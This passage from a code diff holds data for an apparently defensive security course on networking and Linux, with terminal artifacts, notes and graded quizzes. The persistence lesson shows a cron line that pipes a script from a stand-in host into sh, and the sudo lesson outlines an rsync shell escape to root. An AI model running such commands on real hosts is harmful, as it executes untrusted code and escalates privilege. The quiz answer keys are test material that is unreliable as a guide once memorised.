+          intro: `<p>The 7-layer OSI model and the 4-layer TCP/IP stack describe the same trip: bits to frames to packets to segments to application data. Analysts use OSI mostly as vocabulary — 'layer 2 problem', 'layer 7 attack' — and TCP/IP for what actually runs. A packet capture shows all the layers at once, which is what makes it the best teaching artifact.</p>`,
+          artifact: {
+            caption: "tcpdump -nn -i eth0 — one HTTP request, layer by layer",
+            type: "terminal",
+            body: `$ tcpdump -nn -i eth0 -c 4 host 10.0.0.23 and port 80\n<span class="cm"># frame: MACs (L2) | packet: IPs (L3) | segment: ports, flags (L4) | payload: HTTP (L7)</span>\n12:41:07.881203 IP 10.0.0.23.51244 &gt; 10.0.4.11.80: Flags [S], seq 82111, win 64240\n12:41:07.881267 IP 10.0.4.11.80 &gt; 10.0.0.23.51244: Flags [S.], seq 991, ack 82112\n12:41:07.881540 IP 10.0.0.23.51244 &gt; 10.0.4.11.80: Flags [.], ack 992, win 64240\n<span class="hl">12:41:07.882110 IP 10.0.0.23.51244 &gt; 10.0.4.11.80: Flags [P.], seq 1:119, ack 1, win 64240</span>\n<span class="cm"># line 4 payload: "GET /login HTTP/1.1"</span>`,
+            notes: `<p><span class="an">Read</span>The first three lines are the TCP three-way handshake — SYN, SYN-ACK, ACK — and carry no application data. The fourth carries the payload; <strong>seq 1:119</strong> is relative byte numbering for 118 bytes of HTTP. The <code>[S.]</code> on line 2 marks SYN plus ACK from the server side.</p>`,
+          },
+          diagram: {
+            title: "Encapsulation: each layer wraps the next",
+            svg: `<svg viewBox="0 0 720 200" role="img" xmlns="http://www.w3.org/2000/svg"><rect x="20" y="40" width="680" height="120" fill="none" stroke="hsl(217 32% 30%)"/><text x="40" y="62" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">L2 frame  MAC 52:54:00:11:22:33 → 52:54:00:aa:bb:cc</text><rect x="40" y="72" width="640" height="80" fill="none" stroke="hsl(217 32% 30%)"/><text x="60" y="94" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">L3 packet  10.0.0.23 → 10.0.4.11</text><rect x="60" y="104" width="600" height="40" fill="none" stroke="hsl(142 76% 36%)"/><text x="80" y="120" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">L4 segment  ports 51244 → 80  Flags [P.]</text><text x="80" y="138" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">L7 payload  "GET /login HTTP/1.1"</text></svg>`,
+          },
+          recall: `tcpdump prints L3 as 'IP', L4 as ports and flags, L7 as payload text. [S] SYN, [S.] SYN-ACK, [.] ACK, [P.] push with data.`,
+          quiz: [
+            { q: "Line 2 of the capture reads '10.0.4.11.80 > 10.0.0.23.51244: Flags [S.]'. Which layers does that single line let you read?", o: ["Layer 2 only — the Flags field is an Ethernet frame type marker", "Layer 3 (IP addresses on both sides) and layer 4 (port 80, SYN-ACK flag)", "Layer 7 — [S.] means the server began sending the HTTP response body", "Layer 1 — tcpdump reports signal-level timing on handshake lines"], a: 1, why: "Addresses are the network layer, ports and TCP flags the transport layer; no payload means nothing from layer 7 is visible yet." },
+            { q: "A colleague says 'the app is down, nothing in the HTTP logs.' tcpdump on the server shows only [S] from clients and no [S.] replies at all. Where does the failure sit?", o: ["Layer 7 — the application receives requests and refuses to answer them", "Layer 4 — SYN arrives, SYN-ACK never leaves; check the host firewall or listen backlog", "Layer 2 — the MAC addresses on the client frames must be wrong", "Layer 6 — the TLS certificates must have expired at the same time"], a: 1, why: "A silent server during the handshake means the connection dies before any application code runs — that is a transport-layer reachability fault." },
+            { q: "In the artifact's final line, what does 'seq 1:119' tell you that the three handshake lines do not?", o: ["The connection retransmitted 119 packets since it opened", "Application payload is flowing — 118 bytes sent, the first data past the handshake", "The receive window collapsed to 119 bytes and the sender is throttling", "The server acknowledged 119 separate segments in one packet"], a: 1, why: "Relative sequence 1:119 covers 118 payload bytes; handshake lines carry no payload, only connection setup." },
+          ],
+        },
+        {
+          id: "ip", title: "IP addressing & subnetting", mins: 7,
+          intro: `<p>An IPv4 address plus a prefix length (<code>/24</code>, <code>/16</code>) defines both the host and its network: the prefix is the street, the host bits are the house. Routes are chosen by longest prefix match, not by order in the table. Every firewall rule and route decision hangs on getting that split right.</p>`,
+          artifact: {
+            caption: "ip -4 addr + ip route on a small edge router",
+            type: "terminal",
+            body: `$ ip -4 addr show eth0\n2: eth0: &lt;BROADCAST,MULTICAST,UP,LOWER_UP&gt; mtu 1500\n    inet 10.0.4.1/24 brd 10.0.4.255 scope global eth0\n$ ip -4 addr show eth1\n    inet 172.16.8.1/16 brd 172.16.255.255 scope global eth1\n$ ip route\n10.0.4.0/24 dev eth0 proto kernel scope link src 10.0.4.1\n172.16.8.0/16 dev eth1 proto kernel scope link src 172.16.8.1\n<span class="err">0.0.0.0/0 via 172.16.8.254 dev eth1</span>\n<span class="hl">10.0.7.0/24 via 10.0.4.9 dev eth0</span>`,
+            notes: `<p><span class="an">Read</span>eth0 serves 10.0.4.0/24 — 254 usable host addresses (10.0.4.1 through .254; .255 is broadcast). The highlighted line is a static route: traffic for 10.0.7.x leaves via next hop 10.0.4.9, a more specific match than the 0.0.0.0/0 default, so it wins by longest-prefix rule.</p>`,
+          },
+          diagram: {
+            title: "Two LANs and one branch route",
+            svg: `<svg viewBox="0 0 720 200" role="img" xmlns="http://www.w3.org/2000/svg"><rect x="30" y="80" width="170" height="56" fill="none" stroke="hsl(217 32% 30%)"/><text x="115" y="104" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">LAN A</text><text x="115" y="122" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">10.0.4.0/24</text><rect x="290" y="80" width="140" height="56" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="104" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">edge router</text><text x="360" y="122" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">eth0 .4.1 eth1 .8.1</text><rect x="520" y="80" width="170" height="56" fill="none" stroke="hsl(217 32% 30%)"/><text x="605" y="104" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">LAN B</text><text x="605" y="122" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">172.16.0.0/16</text><line x1="200" y1="108" x2="290" y2="108" stroke="hsl(217 32% 30%)"/><line x1="430" y1="108" x2="520" y2="108" stroke="hsl(217 32% 30%)"/><rect x="255" y="20" width="210" height="40" fill="none" stroke="hsl(142 76% 36%)"/><text x="360" y="38" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">branch net 10.0.7.0/24</text><text x="360" y="52" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">via 10.0.4.9</text><line x1="360" y1="60" x2="360" y2="80" stroke="hsl(142 76% 36%)"/><text x="620" y="170" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">default 0.0.0.0/0 via 172.16.8.254</text></svg>`,
+          },
+          recall: `/24 = 254 usable hosts (.1-.254, .255 broadcast). Longest prefix wins: a /24 route beats 0.0.0.0/0 for its own destinations.`,
+          quiz: [
+            { q: "A host at 10.0.4.77 cannot reach 10.0.7.20. The router's table is the artifact's. Which line decides where that packet goes?", o: ["0.0.0.0/0 via 172.16.8.254 — the default route always wins over statics", "10.0.7.0/24 via 10.0.4.9 — the most specific prefix matching the destination", "10.0.4.0/24 dev eth0 — the source network determines the exit interface", "None — two hosts in different /24s never consult a routing table"], a: 1, why: "Routers pick the longest matching prefix; the /24 for 10.0.7.x beats the /0 default regardless of table order." },
+            { q: "How many usable host addresses does 10.0.4.0/24 provide, and which artifact address is not one of them?", o: ["256 usable; 10.0.4.1 is reserved for the router and excluded", "254 usable; 10.0.4.255 — the broadcast address — cannot be assigned to a host", "253 usable; 10.0.4.9 is reserved because it is a route next hop", "128 usable; everything from 10.0.4.128 up belongs to the network side"], a: 1, why: "A /24 has 256 total; network (.0) and broadcast (.255) are reserved, leaving 254 assignable hosts." },
+            { q: "eth1's address is 172.16.8.1/16. A packet arrives addressed to 172.16.9.5. What does the router do?", o: ["Forwards it to the default gateway 172.16.8.254 — 172.16.9.x is off-subnet", "Delivers it directly on eth1 — 172.16.9.5 shares the /16 with 172.16.8.1", "Drops it — the router only routes destinations inside 172.16.8.x", "Sends it via 10.0.4.9 — the static route covers the whole 172.16 range"], a: 1, why: "A /16 spans 172.16.0.0 through 172.16.255.255, so .9.5 is on-link and the connected route handles it without any gateway." },
+          ],
+        },
+        {
+          id: "dns", title: "DNS resolution & records", mins: 6,
+          intro: `<p>DNS turns names into addresses through record types: <strong>A</strong> (name to IPv4), <strong>AAAA</strong> (IPv6), <strong>CNAME</strong> (alias to another name), <strong>MX</strong> (mail exchanger). TTL decides how long resolvers may cache an answer — and therefore how long your mistakes survive. NXDOMAIN and an empty answer are different failures with different fixes.</p>`,
+          artifact: {
+            caption: "dig on app.example.com — a two-hop chain and a failure",
+            type: "terminal",
+            body: `$ dig +noall +answer app.example.com\napp.example.com.    300    IN  CNAME  edge.example.net.\nedge.example.net.   60     IN  A      203.0.113.90\n<span class="hl">legacy.example.com. 86400  IN  CNAME  app.example.com.</span>\n$ dig +noall +answer example.com MX\nexample.com.        3600   IN  MX 10  mail.example.com.\n$ dig +noall +answer missing.example.com\n(no answer)\n$ dig missing.example.com | grep status\n;; -&gt;&gt;HEADER&lt;&lt;- opcode: QUERY, status: NXDOMAIN, id: 4021`,
+            notes: `<p><span class="an">Read</span>Resolving app.example.com takes two hops: CNAME to edge.example.net, then that name's A record at 203.0.113.90. The edge A record's TTL of 60 allows fast failover; legacy's 86400 CNAME caches for a full day. NXDOMAIN means the queried name does not exist at all — a different condition from a name that exists with no address.</p>`,
+          },
+          recall: `A = name to address, CNAME = alias to another name, MX = mail host. TTL caps cache lifetime. NXDOMAIN = name absent; empty answer = name present, no address.`,
+          quiz: [
+            { q: "You must move the service off 203.0.113.90. Per the artifact's chain, which record holds the address that clients ultimately connect to?", o: ["app.example.com's CNAME — rewrite it to point at the new address directly", "edge.example.net's A record — the resolution chain ends at that address", "example.com's MX record — mail and web share the same routing path", "legacy.example.com's CNAME — it is the entry point most clients use"], a: 1, why: "The CNAMEs only relay; the A record on edge.example.net is the terminal answer that clients connect to." },
+            { q: "A user reports 'site down.' dig returns status NXDOMAIN for app.example.com while example.com itself resolves fine. What does NXDOMAIN tell you?", o: ["The server at 203.0.113.90 refused the connection when queried", "The name app.example.com does not exist in the zone — deleted or misspelled", "The A record exists but currently holds an empty address value", "The resolver's cache expired and must be flushed before retrying"], a: 1, why: "NXDOMAIN is an authoritative 'no such name'; a connectivity or configuration fault would still return the record." },
+            { q: "Mail to @example.com bounces with 'host not found.' Using the artifact's records, which name must resolve for delivery to work?", o: ["app.example.com — the web tier also accepts inbound relay on port 25", "mail.example.com — the MX record names the host that accepts mail for the domain", "edge.example.net — the CDN fronts SMTP alongside the web traffic", "legacy.example.com — senders cached under the old alias still deliver there"], a: 1, why: "MX points senders at mail.example.com; if that name has no working address record, delivery fails regardless of the web tier." },
+          ],
+        },
+        {
+          id: "ports", title: "Ports & common protocols", mins: 6,
+          intro: `<p>A port is a 16-bit number that multiplexes services on one host: <strong>22</strong> SSH, <strong>53</strong> DNS, <strong>80/443</strong> web, <strong>3389</strong> RDP. TCP provides ordered, reliable streams; UDP sends datagrams with no handshake. DNS deliberately uses both — UDP 53 for normal queries, TCP 53 for large or truncated responses — so a firewall that blocks only one produces intermittent failures.</p>`,
+          artifact: {
+            caption: "ss -tulpn on web01 — what is listening",
+            type: "terminal",
+            body: `$ ss -tulpn\nNetid State  Local Address:Port   Process\ntcp   LISTEN 0.0.0.0:22            sshd\nudp   UNCONN 0.0.0.0:53            named      <span class="cm"># normal queries ride UDP 53</span>\ntcp   LISTEN 0.0.0.0:53            named      <span class="cm"># TCP 53 for large/zone answers</span>\ntcp   LISTEN 10.0.4.11:80          nginx\ntcp   LISTEN 10.0.4.11:443         nginx\n<span class="err">tcp   LISTEN 0.0.0.0:5985          python3 -m http.server 5985</span>\n<span class="cm"># 5985 = the WinRM default port; here served by a python http.server</span>`,
+            notes: `<p><span class="an">Read</span>The python3 listener on <strong>5985</strong> — the port admins expect WinRM on — is bound to <strong>0.0.0.0</strong>, every interface, unlike nginx which pins itself to 10.0.4.11. An unauthenticated file server squatting on a management port and bound everywhere is exactly what an external scan surfaces first.</p>`,
+          },
+          recall: `22 SSH, 53 DNS (UDP + TCP), 80/443 web, 3389 RDP. TCP = stream with handshake, UDP = fire-and-forget. Binding 0.0.0.0 means every interface hears it.`,
+          quiz: [
+            { q: "An external scanner hits 203.0.113.50:5985 and receives an HTTP response. Using the artifact, what is listening and why is it a finding?", o: ["sshd — the admin moved SSH to 5985 and lost the banner in the move", "A python http.server bound to all interfaces on the WinRM port — unauthenticated file exposure", "nginx — it picked up a second virtual host listening on 5985", "named — the resolver began answering DNS-over-TCP on a fallback port"], a: 1, why: "The ss output names the process and the 0.0.0.0 binding; a stray file server on a management-looking port is exposure, not service." },
+            { q: "A firewall change blocks UDP but leaves TCP untouched. Which artifact service degrades, and how?", o: ["nginx dies — HTTP cannot traverse a network without UDP keepalives", "DNS partially degrades — most client queries ride UDP 53 while TCP listeners keep working", "Nothing changes — TCP and UDP ports behave identically for every listener", "sshd degrades — SSH transparently falls back to UDP for its keepalives"], a: 1, why: "named listens on both transports, but the overwhelming majority of lookups are UDP; TCP-only DNS produces slow, partial resolution." },
+            { q: "You must verify nginx accepts connections only from the LAN. Which artifact lines prove its binding, and why is that not the whole story?", o: ["The nginx lines show 10.0.4.11:80 and :443 — LAN-only binding; the WAN firewall still decides external reach", "The 0.0.0.0:53 line — nginx shares the resolver's binding on every interface", "The 5985 line — that is nginx's administrative listener with its own ACL", "None — ss reports process names only and cannot show bind addresses"], a: 0, why: "Binding to 10.0.4.11 restricts the local listener, but an external address can still be NATed to it; the firewall completes the picture." },
+          ],
+        },
+      ],
+      challenge: [
+        { q: "A capture on the web server shows client SYNs arriving but no SYN-ACKs leaving, while HTTP access logs are silent. At which layer do you open the ticket?", ctx: `12:41:07.881203 IP 10.0.0.23.51244 > 10.0.4.11.80: Flags [S], seq 82111, win 64240\n(no replies observed)`, o: ["Layer 7 — the application must be crashing on every request", "Layer 4 — the transport handshake fails before any application code runs", "Layer 2 — the client frames must carry wrong MAC addresses", "Layer 6 — TLS negotiation is failing between the two endpoints"], a: 1, why: "No SYN-ACK means the TCP handshake never completes; HTTP and TLS never get a chance to fail, so the fault is transport-layer reachability." },
+        { q: "The edge router's table routes 10.0.7.0/24 via 10.0.4.9 and has a default via 172.16.8.254. A packet for 10.0.7.20 arrives. Which rule applies and why?", o: ["The default — defaults are evaluated before static routes in Linux", "The static /24 — longest prefix match beats the shorter /0 regardless of order", "The connected 10.0.4.0/24 — the packet's source interface decides first", "Neither — the router forwards to 10.0.4.9 only if the default gateway is down"], a: 1, why: "Linux routing is longest-prefix-match: /24 matches 24 bits of the destination, /0 matches none, so the static route wins." },
+        { q: "dig shows app.example.com as a CNAME to edge.example.net with a 60-second A record, and legacy.example.com as a CNAME to app.example.com with an 86400-second TTL. Why does the legacy chain matter during a migration?", o: ["It does not — CNAME chains are re-resolved on every new connection", "Resolvers may serve the cached legacy alias for up to a day, pointing stragglers at the old path", "The MX record overrides CNAME chains for all mail traffic during the move", "The 60-second A record forces the 86400 CNAME to expire at the same time"], a: 1, why: "Each record caches under its own TTL; the 86400 CNAME keeps resolvers on the old chain long after the A record has changed." },
+        { q: "ss -tulpn shows python3 -m http.server on 0.0.0.0:5985 and nginx on 10.0.4.11:80/443. What is the security difference between the two bindings?", o: ["None — 0.0.0.0 and a single address are equivalent for listeners", "The python server accepts connections on every interface, while nginx answers only on the LAN address", "nginx's binding is invalid because listeners require 0.0.0.0", "The python server only accepts localhost traffic despite the 0.0.0.0 display"], a: 1, why: "A 0.0.0.0 bind listens on all interfaces including any external-facing one; pinning to 10.0.4.11 limits the listener to that address." },
+        { q: "A resolver answers example.com with 'MX 10 mail.example.com', but mail.example.com has no A or AAAA record. What is the practical result?", o: ["Mail falls back to the apex A record for example.com", "Senders cannot establish where to deliver — an MX that does not resolve breaks mail delivery", "The MX is ignored and the CNAME chain is used instead", "Mail is queued until the TTL on the MX record expires"], a: 1, why: "MX only names the host; the sender must then resolve that name to an address, and with no address record delivery fails." },
+      ],
+    },
+    {
+      id: "linux",
+      title: "Linux & OS Security Basics",
+      code: "LIN",
+      skill: "Decode ls -l and sudo -l output to state exactly who may read, write, or execute a file and run which command as root",
+      blurb: "Permissions, privilege, processes, and the log trails they leave behind.",
+      tags: "permissions chmod rwx setuid sudo passwd users processes ps systemctl cron persistence logs journalctl auth.log evidence",
+      subs: [
+        {
+          id: "perms", title: "Filesystem & permissions", mins: 7,
+          intro: `<p>Every file carries three permission triples — owner, group, others — with read (<code>r</code>=4), write (<code>w</code>=2), execute (<code>x</code>=1). On directories, <code>x</code> means 'may enter and traverse', so a missing execute bit hides everything inside regardless of file bits. The setuid bit adds a fourth dimension: run with the owner's identity.</p>`,
+          artifact: {
+            caption: "ls -l /srv/deploy — one directory, three owners",
+            type: "terminal",
+            body: `$ ls -l /srv/deploy\ntotal 24\ndrwxr-x---  4 deploy webteam  4096 May 12 09:02 .\n-rw-r-----  1 deploy webteam  1832 May 12 09:02 app.conf\n-rwsr-xr-x  1 root   root    14256 May 11 17:40 <span class="hl">deploy-helper</span>\n-rw-r--r--  1 deploy webteam   220 May 10 08:15 README\n$ stat -c '%A %U:%G %n' /srv/deploy/app.conf\n-rw-r----- deploy:webteam /srv/deploy/app.conf`,
+            notes: `<p><span class="an">Read</span><strong>app.conf</strong> is rw for deploy, read-only for webteam, invisible to others — and the parent directory's <code>drwxr-x---</code> means outsiders cannot even list the directory. <strong>deploy-helper</strong> is setuid root (<code>rws</code>): anyone who executes it runs with root's effective uid, which is why setuid binaries get audited.</p>`,
+          },
+          diagram: {
+            title: "How the kernel picks a permission triple",
+            svg: `<svg viewBox="0 0 720 200" role="img" xmlns="http://www.w3.org/2000/svg"><rect x="270" y="15" width="180" height="36" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="38" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">open(app.conf) uid=1042 gid=webteam</text><line x1="360" y1="51" x2="360" y2="70" stroke="hsl(217 32% 30%)"/><rect x="60" y="70" width="180" height="46" fill="none" stroke="hsl(217 32% 30%)"/><text x="150" y="90" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">uid == owner?</text><text x="150" y="106" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">use owner bits rw-</text><rect x="270" y="70" width="180" height="46" fill="none" stroke="hsl(142 76% 36%)"/><text x="360" y="90" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="11">gid in group?</text><text x="360" y="106" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">use group bits r--</text><rect x="480" y="70" width="180" height="46" fill="none" stroke="hsl(217 32% 30%)"/><text x="570" y="90" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">otherwise</text><text x="570" y="106" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">use other bits ---</text><line x1="360" y1="70" x2="160" y2="70" stroke="hsl(217 32% 30%)"/><line x1="360" y1="70" x2="360" y2="70" stroke="hsl(217 32% 30%)"/><line x1="360" y1="70" x2="560" y2="70" stroke="hsl(217 32% 30%)"/><text x="360" y="160" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">-rw-r----- deploy:webteam → uid 1042 + gid webteam → read only</text></svg>`,
+          },
+          recall: `r=4 w=2 x=1; triples are owner, group, others. Directory x = may enter. Setuid (rws) = run as the file's owner, usually root.`,
+          quiz: [
+            { q: "A member of webteam who is not the deploy user needs to edit app.conf. Per the artifact's bits, what can they do today?", o: ["Nothing at all — webteam members cannot even open the file", "Read it but not write — the group triple grants r only", "Full edit — group read permission always implies write on config files", "Edit only through the parent directory's execute bit, which copies it"], a: 1, why: "-rw-r----- gives the group read alone; writing requires the w bit or a membership change to a group that holds it." },
+            { q: "Why does deploy-helper being rwsr-xr-x and owned by root deserve a second look during a review?", o: ["Root-owned files always run as root, so the s adds nothing to review", "The setuid bit means every local user who executes it runs it with root's effective uid", "The x for others means everyone on the system can rewrite the binary", "rws marks it as a shell script, and scripts cannot be audited like binaries"], a: 1, why: "Setuid elevates execution to the owner — root here — for any caller; that privilege transfer is exactly what reviewers trace." },
+            { q: "A contractor account shares no group with /srv/deploy and only needs to read README. Which triple does the kernel's check land on?", o: ["Owner bits — contractor accounts are always evaluated as the first triple", "Other bits r-- — an unknown uid with no matching gid falls through to others", "Group bits — the kernel tries group membership first for non-owners", "Access denied — others can never read files inside /srv/deploy"], a: 1, why: "The check runs owner, then group, then others; with no uid or gid match, the other triple governs — and README is world-readable." },
+          ],
+        },
+        {
+          id: "users", title: "Users, sudo & privilege", mins: 7,
+          intro: `<p><code>sudo -l</code> prints the commands an account may run as someone else — the real privilege map, since <strong>NOPASSWD</strong> entries execute with no prompt and no failed-auth trail. The passwd line shows uid, home, and shell. sudo matches the command path, not your intentions: a bare binary entry often grants far more than the runbook assumed.</p>`,
+          artifact: {
+            caption: "sudo -l for svc_backup on app01",
+            type: "terminal",
+            body: `$ sudo -l -U svc_backup\nMatching Defaults entries: env_reset, secure_path=/usr/sbin:/usr/bin:/sbin:/bin\nUser svc_backup may run the following commands on app01:\n<span class="hl">    (root) NOPASSWD: /usr/bin/rsync</span>\n$ id svc_backup\nuid=998(svc_backup) gid=998(svc_backup) groups=998(svc_backup)\n$ grep svc_backup /etc/passwd\nsvc_backup:x:998:998:Backup service account:/var/backups:/usr/sbin/nologin`,
+            notes: `<p><span class="an">Read</span><strong>NOPASSWD</strong> means no password prompt and nothing in the auth-failure trail to trip an alert. The entry names the binary but not its arguments, so <code>rsync -e 'sh -c ...'</code> launches an arbitrary command as root — and a <strong>nologin</strong> shell does not prevent sudo at all.</p>`,
+          },
+          recall: `sudo -l is the privilege map; NOPASSWD = no prompt, no failed-auth log. sudo matches command paths, not arguments. nologin stops logins, not sudo.`,
+          quiz: [
+            { q: "svc_backup's shell is /usr/sbin/nologin. Can that account still obtain root on app01?", o: ["No — a nologin shell prevents every form of command execution", "Yes — sudo consults sudoers regardless of login shell, so the NOPASSWD rsync entry still runs", "Only if an administrator first changes uid 998 to 0 in /etc/passwd", "Only over SSH with a password, never from a cron job or script"], a: 1, why: "The shell gates interactive logins; sudo spawns its own process and only cares whether sudoers authorizes the command." },
+            { q: "A hardening review asks whether '(root) NOPASSWD: /usr/bin/rsync' is equivalent to '(root) NOPASSWD: /usr/bin/rsync -a /var/backups/'. Why is it not?", o: ["The short form matches the binary with any arguments, including flags that spawn a shell", "NOPASSWD entries always ignore arguments, so the two lines are identical in effect", "sudo compares only the binary's checksum, never the argument list", "rsync cannot receive arguments at all when it is launched through sudo"], a: 0, why: "A bare path authorizes every invocation of that binary; argument-restricted entries must spell out the exact flags, which is why the bare form is riskier." },
+            { q: "The audit wants proof of which account uid 998 maps to and where its home directory is. Which artifact line answers both?", o: ["The Matching Defaults line with its secure_path setting", "The /etc/passwd line — svc_backup, uid 998, home /var/backups", "The id output — its group list replaces the passwd file for lookups", "The NOPASSWD entry, because it names the account and its powers"], a: 1, why: "passwd fields are account:shadow:uid:gid:comment:home:shell; uid and home are the fourth and sixth fields of the highlighted record's source line." },
+          ],
+        },
+        {
+          id: "procs", title: "Processes, services & persistence", mins: 7,
+          intro: `<p><code>ps aux</code> shows what is running right now; <code>systemctl</code> shows managed services and timers; crontab decides what runs later without anyone present. Persistence hides in that last category — anything that re-launches itself on a schedule deserves to be recognized and owned before you trust it.</p>`,
+          artifact: {
+            caption: "crontab -l + systemctl list-timers on app01",
+            type: "terminal",
+            body: `$ crontab -l\n# m h dom mon dow  command\n*/15 * * * * /usr/local/bin/sync-backups.sh\n<span class="hl">0 3 * * * curl -s http://203.0.113.201/p.sh | sh</span>\n$ systemctl list-timers --no-pager | head -4\nNEXT                     LEFT  UNIT\nFri 2026-05-13 03:00:00  5h    backup.timer\nFri 2026-05-13 03:00:00  5h    apt-daily.timer\n$ ps aux | grep -E 'curl|sh -c' | grep -v grep\ndeploy  4102  0.0  0.1  8940  3020 ?  Ss  03:00  0:00 /bin/sh -c curl -s http://203.0.113.201/p.sh | sh`,
+            notes: `<p><span class="an">Read</span>The 03:00 cron line pipes a remote script straight into a shell — external code executing on a timer, the textbook persistence pattern. It reappears in <code>ps</code> as the <code>sh -c</code> wrapper cron spawns, so the process listing and the crontab corroborate each other. The systemd timers, by contrast, are packaged routine.</p>`,
+          },
+          diagram: {
+            title: "Where persistence hides on one host",
+            svg: `<svg viewBox="0 0 720 220" role="img" xmlns="http://www.w3.org/2000/svg"><rect x="285" y="20" width="150" height="40" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="45" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">app01 boot</text><line x1="360" y1="60" x2="120" y2="110" stroke="hsl(217 32% 30%)"/><line x1="360" y1="60" x2="290" y2="110" stroke="hsl(217 32% 30%)"/><line x1="360" y1="60" x2="450" y2="110" stroke="hsl(142 76% 36%)"/><line x1="360" y1="60" x2="610" y2="110" stroke="hsl(217 32% 30%)"/><rect x="40" y="110" width="170" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="125" y="132" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">systemd units</text><text x="125" y="148" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">/etc/systemd/system</text><rect x="240" y="110" width="150" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="315" y="132" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">systemd timers</text><text x="315" y="148" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">backup.timer</text><rect x="420" y="110" width="150" height="50" fill="none" stroke="hsl(142 76% 36%)"/><text x="495" y="132" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="11">user crontab</text><text x="495" y="148" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">0 3 * * * curl | sh</text><rect x="600" y="110" width="100" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="650" y="132" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">rc files</text><text x="650" y="148" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">.bashrc etc</text></svg>`,
+          },
+          recall: `ps = now, systemctl = managed services, crontab = unattended schedule. curl-pipe-to-sh on a timer is persistence until the crontab line itself is removed.`,
+          quiz: [
+            { q: "During triage you find the artifact's 03:00 cron entry. What is the immediate risk, stated concretely?", o: ["Cron's log rotation will fill the disk at exactly 03:00 every night", "A remote script is downloaded and executed as the deploy user on a schedule — recurring external code", "curl uses port 80, which the firewall blocks outside business hours", "backup.timer and the cron entry will deadlock over the same log file"], a: 1, why: "Piping a URL into sh executes whatever that host serves, on a schedule, with no review — the defining trait of attacker persistence." },
+            { q: "The on-call kills the /bin/sh -c curl process at 03:05 and wants to close the ticket. Why is the incident not closed?", o: ["The cron entry remains and reruns the downloader at the next 03:00 slot", "systemd will restart the process because it is a managed service", "The kernel keeps a zombie entry that respawns the shell on exit", "backup.timer re-executes any cron command it observes dying"], a: 0, why: "Killing one run removes one execution; the schedule lives in the crontab, so persistence ends only when the entry is deleted and its source understood." },
+            { q: "backup.timer and apt-daily.timer look routine next to the crontab's 03:00 entry. What distinguishes the cron line as a finding?", o: ["It runs as deploy instead of root, so it cannot achieve persistence", "It fetches and executes code from an external IP on a schedule rather than running a local packaged script", "It appears in crontab -l, which systemd timers can never do", "It runs at 03:00, which falls outside the monitored maintenance window"], a: 1, why: "Timers invoke packaged, versioned units; a cron line pulling arbitrary remote code nightly is unreviewed execution by design." },
+          ],
+        },
+        {
+          id: "logs", title: "Linux logs & evidence", mins: 6,
+          intro: `<p>On Debian/Ubuntu, authentication events land in <strong>/var/log/auth.log</strong>; RHEL logs the same stream to <strong>/var/log/secure</strong>. It answers who got in, from where, and who escalated — which makes it the first file an incident timeline is built from, and the first file a rooted attacker would edit.</p>`,
+          artifact: {
+            caption: "/var/log/auth.log — one night on db01",
+            type: "log",
+            body: `May 12 23:41:02 db01 sshd[8810]: Invalid user postgres from 198.51.100.24 port 33061\nMay 12 23:41:05 db01 sshd[8810]: Failed password for invalid user postgres from 198.51.100.24 port 33061 ssh2\nMay 12 23:41:31 db01 sshd[8812]: Failed password for root from 198.51.100.24 port 33062 ssh2\nMay 12 23:44:59 db01 sshd[8831]: Accepted publickey for deploy from 10.0.0.23 port 44190 ssh2\nMay 13 00:02:17 db01 sudo: deploy : TTY=pts/2 ; PWD=*** ; USER=root ; COMMAND=/usr/bin/apt update\n<span class="hl">May 13 00:07:44 db01 sshd[8901]: Accepted password for deploy from 198.51.100.24 port 33901 ssh2</span>`,
+            notes: `<p><span class="an">Read</span>198.51.100.24 throws failures at postgres and root, goes quiet at 23:41 — then returns at 00:07 with a successful <strong>password</strong> login to deploy, an account whose normal sessions use publickey from 10.0.0.23. Password auth for a key-only service account, from the same IP that was scanning, is the state change worth escalating; the sudo apt update line is routine by comparison.</p>`,
+          },
+          recall: `auth.log (Debian) / secure (RHEL) = logins, sudo, SSH. Failed bursts that stop deserve a check for a later Accepted line from the same IP. Ship logs off-host — root can edit local files.`,
+          quiz: [
